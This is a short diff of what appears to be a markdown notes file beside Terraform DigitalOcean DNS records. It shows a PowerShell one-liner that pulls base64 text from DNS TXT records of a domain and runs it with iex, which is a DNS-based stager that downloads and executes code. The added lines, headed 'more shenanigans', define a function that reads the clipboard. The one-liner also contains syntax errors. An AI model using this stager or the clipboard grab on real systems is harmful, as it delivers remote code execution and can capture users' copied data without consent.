@@ -38,3 +38,11 @@ resource "digitalocean_record" "doninjatxt1" {
 ```
 $z='';$n=1..2;ForEach ($i in $n) { $z += ((resolve-dnsname -type txt $icrapdomain.org).strings) }; iex((System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String($z))))
 ```
+
+more shenanigans
+```
+function Get-ClipboardText{
+	Add-Type -AssemblyName 'PresentationCore'
+	Write-Output ([System.Windows.Clipboard]::GetText())
+}
+```
